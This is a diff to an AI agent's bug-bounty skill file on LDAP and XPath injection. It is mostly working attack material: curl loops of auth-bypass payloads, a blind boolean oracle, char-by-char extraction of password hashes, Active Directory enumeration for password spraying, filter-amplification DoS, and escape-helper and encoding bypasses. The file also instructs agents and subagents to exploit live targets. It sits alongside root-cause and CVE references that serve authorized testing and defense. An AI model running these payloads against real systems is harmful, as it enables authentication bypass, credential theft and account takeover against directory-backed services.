@@ -132,17 +132,23 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-LDAP — LDAP Injection & XPath Injection
-
 ## Crown Jewel Targets
 
-LDAP injection bypassing authentication = Critical. AD data exfiltration = High.
+LDAP injection is the directory-service cousin of SQL injection: user input threaded unescaped into an RFC 4515 **search filter** or RFC 4514 **Distinguished Name** rewrites the query the directory executes under the application's bind account. The pay ceiling is auth bypass and directory data theft.
 
 **Highest-value chains:**
-- **LDAP auth bypass** — `admin)(|(password=*)` breaks LDAP filter → login without password
-- **AD user enumeration** — wildcard LDAP queries enumerate all Active Directory users, emails, groups
-- **XPath injection auth bypass** — `' or '1'='1` in XPath query → bypass XML-based auth
-- **LDAP blind exfil** — char-by-char attribute extraction via boolean response differences
+- **LDAP auth bypass** — inject an always-true filter into the login username (`*`, `*)(uid=*))(|(uid=*`) → authenticate without valid credentials → admin/SSO entrypoint (Critical)
+- **AD data exfiltration** — blind char-by-char extraction of `userPassword` hashes, `memberOf`, `sAMAccountName`, `userPrincipalName` through a boolean oracle (High; offline crack if hashes are stored)
+- **OpenAM/ForgeRock Webfinger oracle** — unauthenticated lookup returns 200/404 per username or password prefix → automated password-hash + session-token recovery (CVE-2021-29156 class, High)
+- **Filter-amplification DoS** — a crafted wildcard filter makes the directory process a huge result set → LDAP-injection DoS (Medium)
+- **XPath injection adjacency** — the same "string-concatenated query language" logic applies to `[]` XPath predicates on XML auth stores (`' or '1'='1` bypass); treat both as one family (Critical when XML-backed auth)
+
+**Asset types that pay most:**
+- Corporate SSO / login pages backed by Active Directory, OpenLDAP, ADAM/LDS, SunOne
+- User-search / address-book / directory-lookup features (meemo `profile(identifier)`, pgAdmin auth)
+- Password-reset and user-lookup flows that consult a directory (OpenAM Webfinger)
+- JNDI/JMX config and LDAP-auth adapter fields (parse-server `authData.id`, HertzBeat)
+- Registration flows writing fields into (and reading fields from) the directory (DoD #359290)
 
 ---
 
@@ -150,82 +156,131 @@ LDAP injection bypassing authentication = Critical. AD data exfiltration = High.
 
 ```
 Corporate SSO login pages
-Active Directory integrated authentication
-Windows environments (IIS + AD)
-/api/ldap/* , /api/directory/*
-XML-based config files or data stores
-/api/search with corporate directory integration
-Error messages: javax.naming.*, LDAP Error Code 49, LDAPException
+Active Directory integrated authentication (Windows + IIS)
+LDAP user-search / address book / directory lookup features
+User-lookup / password-reset / forgot-password flows
+SSO bind backends and group-membership checks
+JNDI config fields and LDAP auth adapters
+/api/ldap/* , /api/directory/* , /api/search (corporate directory integration)
+XML-based config/data stores (XPath adjacency: //user[username='..'])
 ```
+
+**Error / fingerprint signals:**
+```
+javax.naming.NameNotFoundException
+LDAP Error Code 49  (invalid credentials)
+LDAPException: Invalid DN Syntax
+com.sun.jndi.ldap
+"Unbalanced parentheses"  (filter parse error → 500)
+```
+
+**Behavioral signals:**
+- Username `*` "logs in" or jumps the result count way up (wildcard → presence search)
+- Garbage credentials succeed (auth bypass pre-built)
+- Login/search response time spikes on long filter payloads (amplification DoS)
+- 200-vs-404 difference on username prefixes (boolean oracle — #1278891)
 
 ---
 
 ## Step-by-Step Hunting Methodology
 
-### Phase 1 — Detect LDAP Backend
+### Phase 1 — Detect the LDAP backend
+
 ```bash
-# Inject wildcard in username — LDAP wildcard matches any value
+# Wildcard in username — LDAP '*' matches any value; flips a lookup into a presence search
 curl -s -X POST https://$TARGET/api/login \
   -H "Content-Type: application/json" \
-  -d '{"username": "*", "password": "*"}' | \
-  grep -i "invalid\|error\|ldap\|directory"
+  -d '{"username": "*", "password": "*"}' | grep -io "invalid\|error\|ldap\|directory"
 
-# Look for LDAP error messages:
-# javax.naming.NameNotFoundException
-# LDAP Error Code 49
-# LDAPException: Invalid DN Syntax
-# com.sun.jndi.ldap
-
-# Try invalid LDAP chars to trigger errors
+# Trigger LDAP parse errors with bare metacharacters
 curl -s -X POST https://$TARGET/api/login \
-  -d "username=test)(&(uid=*)&password=test" | \
-  grep -i "error\|exception\|ldap"
+  -d 'username=test)(&(uid=*)&password=test' | grep -io "error\|exception\|ldap\|javax.naming"
+
+# Response-length oracle: does '*' vs 'x' change the byte count?
+curl -s -o /dev/null -w '%{size_download}\n' -X POST https://$TARGET/api/login \
+  -d 'username=*&password=x'
+curl -s -o /dev/null -w '%{size_download}\n' -X POST https://$TARGET/api/login \
+  -d 'username=x&password=x'
 ```
 
-### Phase 2 — LDAP Auth Bypass Payloads
+### Phase 2 — Auth-bypass payload loop
+
 ```bash
-# Normal LDAP filter: (&(uid=USERNAME)(password=PASSWORD))
-# Injection breaks the filter to always return true
+# Normal filter shape: (&(uid=USER)(userPassword=PASS))  or  (|(uid=USER)(mail=USER)...)
+# Break it so the whole filter collapses to TRUE (or to a presence search).
 
 USERNAME_PAYLOADS=(
+  "*"
   "admin)(&"
   "*)(uid=*))(|(uid=*"
   "admin)(|(uid=*)"
-  "*)(&"
-  "admin)%00"
+  "admin)(!(cn=*"
+  "admin)(&)(|(uid=*"
+  "*)(|(password=*"          # with pass=test)
+  "admin))%00"                # NUL truncation — trailing filter never parsed
 )
 
 for PAYLOAD in "${USERNAME_PAYLOADS[@]}"; do
   RESP=$(curl -s -X POST https://$TARGET/api/login \
     -H "Content-Type: application/json" \
-    -d "{\"username\": \"$PAYLOAD\", \"password\": \"anything\"}" | head -c 200)
+    -d "{\"username\": \"$PAYLOAD\", \"password\": \"anything\"}" | head -c 300)
   echo "PAYLOAD: $PAYLOAD"
   echo "RESPONSE: $RESP"
   echo "---"
 done
 ```
 
-### Phase 3 — LDAP Blind Data Exfiltration
-```bash
-# Blind injection: enumerate first char of admin password
-# Different response length/behavior when char matches
+### Phase 3 — Build the boolean oracle (blind exfil ground truth)
 
-for CHAR in a b c d e f g h i j k l m n o p q r s t u v w x y z 0 1 2 3 4 5 6 7 8 9; do
-  LEN=$(curl -s -o /dev/null -w "%{size_download}" \
-    -X POST https://$TARGET/api/login \
-    -H "Content-Type: application/json" \
-    -d "{\"username\": \"admin)(password=$CHAR*))(&(uid=x\", \"password\": \"x\"}")
-  echo "$CHAR: $LEN bytes"
-done
-# Char with different byte count = match
+1. Send the TRUE filter → record response R_true.
+2. Send the FALSE filter → record response R_false.
+3. If R_true != R_false consistently (login-status, byte length, 200/404, latency), the oracle is usable.
+
+```bash
+# TRUE  (matches everything with an objectClass)
+curl -s -X POST https://$TARGET/api/login \
+  -d 'username=*)(objectClass=*))(&objectClass=void&password=x' | wc -c
+# FALSE (matches nothing)
+curl -s -X POST https://$TARGET/api/login \
+  -d 'username=void)(objectClass=void))(&objectClass=void&password=x' | wc -c
 ```
 
-### Phase 4 — XPath Injection
-```bash
-# XPath is used in XML-based auth systems
-# Normal: //users/user[name/text()='ADMIN' and password/text()='PASS']
-# Bypass: ' or '1'='1
+### Phase 4 — Blind char-by-char extraction
 
+```bash
+# Prefix probe: (sn=admin AND password=M*) vs (password=MA*) → narrows one char at a time
+for CHAR in a b c d e f g h i j k l m n o p q r s t u v w x y z 0 1 2 3 4 5 6 7 8 9 _ @ - / ( ) ! $ % ^ [ ] : ; .; do
+  LEN=$(curl -s -o /dev/null -w '%{size_download}' -X POST https://$TARGET/api/login \
+    -H "Content-Type: application/json" \
+    -d "{\"username\": \"admin)(password=$CHAR*))(&(uid=x\", \"password\": \"x\"}")
+  echo "$CHAR: $LEN"     # oracle-flipping char is the next prefix character
+done
+```
+
+### Phase 5 — Attribute name + AD enumeration
+
+```bash
+# Discover which schema attributes the bind account can read.
+# Brute the ATTRIBUTE SLOT, not the value:  login=*)('<attr>'=*)) \x00
+for ATTR in uid cn sn mail userPassword sAMAccountName memberOf userPrincipalName employeeNumber; do
+  RESP=$(curl -s -X POST https://$TARGET/api/search -H "Content-Type: application/json" \
+    -d "{\"query\": \"*)($ATTR=*\"}")
+  echo "$ATTR → ${#RESP} bytes"
+done
+
+# Username-prefix enumeration for spray lists — does 'a*' match any AD user?
+for LETTER in a b c d e f g h i j k l m n o p q r s t u v w x y z; do
+  COUNT=$(curl -s -X POST https://$TARGET/api/search -H "Content-Type: application/json" \
+    -d "{\"query\": \"$LETTER*\"}" | python3 -c \
+    "import sys,json;print(len(json.load(sys.stdin).get('users',[])))" 2>/dev/null)
+  echo "Prefix '$LETTER': ${COUNT:-unknown}"
+done
+```
+
+### Phase 6 — XPath injection (adjacent sink)
+
+```bash
+# XML-backed auth:  //users/user[name/text()='ADMIN' and password/text()='PASS']
 XPATH_PAYLOADS=(
   "' or '1'='1"
   "' or 1=1 or 'x'='y"
@@ -233,68 +288,182 @@ XPATH_PAYLOADS=(
   "admin' or '1'='1"
   "' or ''='"
 )
-
 for PAYLOAD in "${XPATH_PAYLOADS[@]}"; do
-  ENCODED=$(python3 -c "import urllib.parse; print(urllib.parse.quote('$PAYLOAD'))")
-  RESP=$(curl -s -X POST https://$TARGET/api/login \
-    -d "username=$ENCODED&password=test" | head -c 200)
-  echo "$PAYLOAD → $RESP"
-  echo "---"
+  curl -s -X POST https://$TARGET/api/login \
+    --data-urlencode "username=$PAYLOAD" --data-urlencode "password=test" | head -c 200
+  echo "  ← $PAYLOAD"
 done
-```
-
-### Phase 5 — Active Directory Enumeration
-```bash
-# Wildcard enumeration — does 'a*' match AD users starting with 'a'?
-for LETTER in a b c d e f g h i j k l m n o p q r s t u v w x y z; do
-  RESP=$(curl -s https://$TARGET/api/search \
-    -H "Content-Type: application/json" \
-    -d "{\"query\": \"$LETTER*\"}")
-  COUNT=$(echo "$RESP" | python3 -c \
-    "import sys,json; d=json.load(sys.stdin); print(len(d.get('users',[])))" 2>/dev/null)
-  echo "Prefix '$LETTER': ${COUNT:-unknown} results"
-done
-```
-
-### Phase 6 — LDAP Attribute Extraction
-```bash
-# Extract user attributes via filter injection
-# Test: does (mail=admin@target.com) return different response than (mail=x)?
-curl -s -X POST https://$TARGET/api/directory/search \
-  -H "Content-Type: application/json" \
-  -d '{"filter": "(mail=admin@target.com)"}' | head -5
-
-curl -s -X POST https://$TARGET/api/directory/search \
-  -H "Content-Type: application/json" \
-  -d '{"filter": "(|(mail=*)(uid=*))"}' | head -5
 ```
 
 ---
 
-## Chain Table
+## Payload & Detection Patterns
 
-| LDAP finding | Chain to | Impact |
-|-------------|----------|--------|
-| Auth bypass | Admin panel access | Full admin control |
-| AD user enumeration | Username list → credential spray | Mass ATO risk |
-| Group membership exfil | Identify admin accounts | Targeted attacks |
-| Blind LDAP confirmed | Extract password hashes (if stored in LDAP) | Offline crack |
+**Filter grammar you are weaponizing** (#906959/#907311 are simple versions of these):
+```
+(&)             = absolute TRUE
+(|)             = absolute FALSE
+(attr=*)        = presence filter (matches any entry carrying that attribute)
+(&(uid=..)(userPassword=..))   normal login filter
+```
+
+**Auth-bypass payloads (username slot):**
+```
+*
+admin)(&
+*)(uid=*))(|(uid=*
+admin)(|(uid=*)
+admin)(!(cn=*
+admin)(&)(|(uid=*
+*)(|(password=*           (with password=test))
+admin))%00                NUL truncates trailing filter (OpenLDAP-friendly)
+```
+
+**Blind-probe pairs (TRUE vs FALSE):**
+```
+TRUE : *)(objectClass=*))(&objectClass=void
+FALSE: void)(objectClass=void))(&objectClass=void
+```
+
+**Char-by-char prefix probes:**
+```
+(&(sn=administrator)(password=M*))   → oracle TRUE  when next char is 'M'
+(&(sn=administrator)(password=MA*))  → oracle TRUE  when 'A' follows
+```
+
+**Attribute-name brute slot:**
+```
+*)('<attr>'=*)) \x00
+```
+
+**XPath payloads:**
+```
+' or '1'='1
+' or 1=1 or 'x'='y
+x' or name()='username' or 'x'='y
+```
+
+**Detection responses:**
+```
+# Auth bypass confirmed:
+200 with authenticated session where wrong-password normally yields 401/redirect-to-login
+
+# Blind oracle confirmed:
+byte-length / status delta between TRUE and FALSE filter,
+e.g. #1278891 OpenAM Webfinger: 200 OK when username prefix exists, 404 when not
+
+# Errors that confirm an LDAP sink:
+javax.naming.NameNotFoundException / LDAP Error Code 49 / Unbalanced parentheses / LDAPException
+```
+
+**Oracle rules:** 1) collect the baseline normal response first; 2) TRUE filter → distinct response; 3) FALSE filter → different response; 4) if both differ consistently the oracle is usable, then run prefix–suffix enumeration. Feeds WSTG-INPV-06.
 
 ---
 
-## Validation
+## Common Root Causes
 
-- ✅ Auth bypass: logged in without correct credentials via LDAP injection
-- ✅ AD enumeration: able to list users/groups from directory
-- ✅ XPath bypass: authentication succeeded with `' or '1'='1` payload
+1. **Username / identifier concatenated into a filter without RFC 4515 escaping** — the `\2a \28 \29 \5c \00` specials are never escaped (#906959, #907311, CVE-2024-54852, CVE-2025-12764, CVE-2026-31828).
+2. **Attribute name and value conflated in the same untrusted string** — the app lets one field influence *which* attribute is compared, enabling attribute-slot brute force (#906959 OR-filter, CVE-2023-33201).
+3. **The bind account is over-privileged** — filters run under the app/service account, so any reachable filter reads everything that account can: `memberOf`, `userPassword`, tokens (CVE-2023-0476 AD read/write, CVE-2023-23749 LDAP dump).
+4. **Verbose LDAP/parser errors surfaced to the client** — "Unbalanced parentheses", `LDAPException` stack traces confirm the sink and guide payload construction.
+5. **Missing boolean-oracle hardening** — the app returns observably different responses for found-vs-not-found (status, length, timing), handing attackers a clean blind channel (#1278050, #1278891).
+6. **Sanitizer bypass in the escape helper itself** — a guard like `ldap.filter.escape_filter_chars` fails on exotic argument types (CVE-2025-61911 list/dict `escape_mode=1`), so the "safe" wrapper is the vuln.
+7. **Directory-version behavioral differences not accounted for** — OpenLDAP parses only the first complete filter, ADAM/Microsoft LDS throws on a double filter, SunOne executes both; a payload tuned wrong is a false negative.
 
-**Severity:**
-- Auth bypass as admin: Critical
-- AD user/group enumeration: Medium-High
-- Blind LDAP confirmed, no useful exfil: Medium
-- CVSS 3.1: Critical (9.1 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N) — auth bypass as admin
-- CVSS 3.1: High (7.5 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N) — AD enumeration
-- CVSS 3.1: Medium (5.3 AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N) — blind LDAP, no exfil
+---
+
+## Bypass Techniques
+
+- **Always-TRUE collapse** — `(&`, `)(|(uid=*`, `)(&)` are the classic filter-closing breaks; prefer a single syntactically valid filter (OpenLDAP only parses the first complete one, so `admin)(&)` beats multi-filter guesses).
+- **Presence-filter flipping** — bare `*` turns `(uid=USER)` into `(uid=*)` presence; `admin)(objectClass=*)` broadens to every entry with an objectClass.
+- **NUL truncation** — `admin))%00` (and `\00`) stops the parser mid-filter; strips whatever the app appended (password clause).
+- **Double-filter adjacency** — `*)(uid=*))(|(uid=*` re-opens the closing paren and appends an OR; watch the directory flavor (ADAM throws on doubles → time the response instead).
+- **Literal-escape smuggling** — if metachars are filtered, use RFC 4515 escapes: `\28` `(`, `\29` `)`, `\2a` `*`, `\5c` `\`, `\00` NUL, `\2f` `/`; double-URL-encode where the app decodes once.
+- **Sanitizer bypass** — if the app calls an escape helper, feed it the exotic types the helper mishandles (CVE-2025-61911: a `list`/`dict` `assertion_value` with `escape_mode=1`).
+- **Filter-amplification DoS** — a long `*)(cn=*)(cn=*)(cn=*...` chain makes the DC process a massive filter; measure elapsed time, not a status code.
+- **XPath adjacency** — when XML stores back lookups, use SQL-style `' or '1'='1` and blind `string-length()`/`substring()` probes; XPath has no ACL, the whole document is queryable.
+- **Encoding stack** — mix `\28`/`\29`/URL-encoding/UTF-8 overlong forms to defeat a naive blacklist before declaring a filter a true control. (`\\28` is `(`, `\\29` is `)` — the RFC 4515 escape forms.)
+
+---
+
+## Gate 0 Validation
+
+Before reporting (per the WSTG evidence checklist), you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
+
+1. **Real auth bypass** — log in successfully with an injected username (`*` or `*)(uid=*))(|(uid=*`) plus a NON-matching password, receiving the authenticated session/app-state that a normal wrong-password attempt does not receive. A "user not found" flake is not a bypass.
+2. **Real data extraction** — use a working boolean oracle (TRUE-vs-FALSE response diff on the *live* target) to extract at least one non-trivial attribute value char-by-char (e.g. first bytes of a stored `userPassword` hash, or an attribute the app never displays).
+3. **Confirmed filter-execution oracle** — for XPath: an XML-backed auth succeeds with `' or '1'='1` despite a wrong password.
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- "Server got slower" filter-amplification DoS with no reproducible oracle
+- "Error message changed" reflection with no data read and no auth consequence
+- Static filter-analysis or version-string matches (version_based confidence only)
+
+Severity guide: auth bypass (admin/SSO) = Critical (CVSS 9.1 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N); directory/AD data exfil confirmed = High (7.5); blind LDAP confirmed, no useful exfil = Medium (5.3); filter-amplification DoS = Medium.
+
+---
+
+## Real Impact Examples
+
+**Scenario A — ForgeRock OpenAM Webfinger LDAP injection → password-hash/session oracle (#1278050 + #1278891).** An OpenAM host exposed the Webfinger protocol (CVE-2021-29156): unauthenticated username/password prefix probes returned **200 OK** when the prefix matched a directory value and **404** when not. The researcher chained char-by-char enumeration to recover password hashes and session tokens. Lesson: a lookup-or-404 endpoint is a full blind LDAP oracle; test prefix enumeration on every directory-backed lookup.
+
+**Scenario B — Filter-amplification DoS in Node LDAP auth modules (#906959 + #907311).** `cloudron-surfer` v5.9.0 and `meemo-app` v1.9.2 dropped the login username unescaped into an OR filter `(|(uid=..)(username=..)(sAMAccountName=..))`; a long `*)(cn=*` chain produced a huge filter the directory evaluated for a long time → denial of service. Lesson: timing is the first oracle when the directory chokes on your filter.
+
+**Scenario C — Teedy LDAP username injection → password spray (CVE-2024-54852).** An unauthenticated attacker LDAP-injects the login `username` to create arbitrary accounts and spray passwords. Lesson: an injectable LDAP login is an account-farming primitive, not just a bypass.
+
+**Scenario D — Parse Server bind-DN manipulation → group-membership bypass (CVE-2026-31828).** `authData.id` interpolated unescaped into DN strings and group-search filters; a privileged LDAP user could steer the bind DN and skip group checks → privilege escalation. Lesson: test bind-DN and membership-check parameters, not only the username slot.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 5 verified public HackerOne LDAP disclosures and 9 verified CVEs (all confirmed against HackerOne report text, NVD, or vendor advisory). Coverage: **5 cited-by-ID + 9 CVEs + 0 fabricated**. Excluded as unverifiable: #1054282, #2414707, CVE-2026-49268, CVE-2026-40459, CVE-2026-0636, EUVD-2026-16573.
+
+**HackerOne reports:**
+- **#906959** — Node modules (cloudron-surfer): login username unescaped into an OR filter → crafted long filter = DoS via LDAP injection (Root Cause 1/5).
+- **#907311** — Node modules (meemo-app): same researcher/class; `identifier`/username interpolated into an LDAP filter in `users.js` → DoS (Root Cause 1).
+- **#1278050** — U.S. DoD: ForgeRock OpenAM CVE-2021-29156 — Webfinger LDAP injection giving unauthenticated char-by-char retrieval of password hashes/session tokens (Root Cause 5).
+- **#1278891** — U.S. DoD: second OpenAM host, same CVE; working username-existence oracle (200 if prefix exists, 404 if not) reused against password values (Root Cause 5).
+- **#359290** — U.S. DoD: LDAP injection in the user-registration flow by injecting invalid LDAP characters into a user-supplied field (Root Cause 1).
+
+**CVEs:**
+- **CVE-2021-29156** — ForgeRock OpenAM <13.5.1 Webfinger LDAP injection → unauthenticated char-by-char retrieval of password hashes/session tokens/private keys (CWE-74, 7.5).
+- **CVE-2024-54852** — Teedy 1.9–1.12: injectable `username` → arbitrary account creation + password spray (CWE-90).
+- **CVE-2025-12764** — pgAdmin ≤9.9: username unescaped into search filter; `*` injection → huge result sets → DoS (CWE-90, 7.5).
+- **CVE-2023-23749** — Joomla LDAP-integration extension: unsanitized username POST param → dump arbitrary LDAP contents (CWE-74).
+- **CVE-2023-0476** — Tenable.sc ≤5.23.1: authenticated blind LDAP injection → generate/manipulate AD data via the app account (CWE-74, 6.5).
+- **CVE-2023-33201** — Bouncy Castle Java <1.74: `X509LDAPCertStoreSpi` puts an X.500 subject name unescaped into a search filter → blind LDAP injection + attribute enumeration (5.3).
+- **CVE-2025-61911** — python-ldap <3.4.5: `ldap.filter.escape_filter_chars` bypass via crafted list/dict `assertion_value` with `escape_mode=1` → injection in relying apps (CWE-75/843, 5.5).
+- **CVE-2026-31828** — Parse Server: `authData.id` unescaped into DN strings + group-search filters → bind-DN manipulation + group-membership bypass (privilege escalation, CWE-90, 6.0).
+- **CVE-2025-48208** — Apache HertzBeat ≤1.7.2: JNDI-based LDAP query construction fails to neutralize special elements → authenticated arbitrary script execution (CWE-90, 8.8).
+
+**Excluded (unverifiable / out of class):**
+- **#1054282** — CRLF/protocol injection through a stored LDAP password field reaching SMTP/Redis, not filter injection.
+- **#2414707** — auth bypass via `/GxSessionIfc.php`, a session-logic bug, not LDAP injection.
+- **CVE-2026-49268 (Apache Shiro), CVE-2026-40459 (Pac4j), CVE-2026-0636 (Bouncy Castle), EUVD-2026-16573 (Dovecot `auth_username_chars`)** — seen only on aggregator/mirror pages; no NVD/cve.org record confirmed.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (endpoint, injected username/filter, request→response pairs, oracle observations) to the subagent.
+2. The subagent must independently reproduce the **auth bypass** (authenticated session with a non-matching password) or the **char-by-char data extraction** through the boolean oracle on the live target — not restate the hypothesis.
+3. For XPath variants, the subagent must confirm the XML-backed auth succeeds with the injected predicate.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "error message changed" or "server got slower" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-ato`** — LDAP auth bypass or directory-oracle username enumeration feeds account-takeover chains: enumerate valid accounts via the oracle → spray/password-reuse → ATO.
+- **`hunt-authorization`** — group-membership/role attribute exfiltration (`memberOf`, `sAMAccountName`) identifies admin accounts and privilege-escalation targets; bind-DN abuse is privilege escalation (CVE-2026-31828).
+- **`hunt-nosqli`** — same "broken logic-injection behind auth" family; a NoSQL `$ne`/`$gt` logic bypass is the Mongo-type twin of `*)(uid=*` filter closing.
+- **`hunt-credential-attack`** — the extracted `userPassword` hashes and enumerated username lists are the direct input to password spray / hash cracking.
+- **`hunt-ssti` / `hunt-xpath`-adjacent** — XPath injection on XML auth stores is the sibling sink; test `' or '1'='1` wherever an XML datastore backs a lookup.
+- **`security-arsenal`** — RFC 4515 escape table, attribute wordlists, and blind-LDAP extraction loops.
+- **`wstg`** — WSTG-INPV-06 (LDAP injection) is the governing test; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
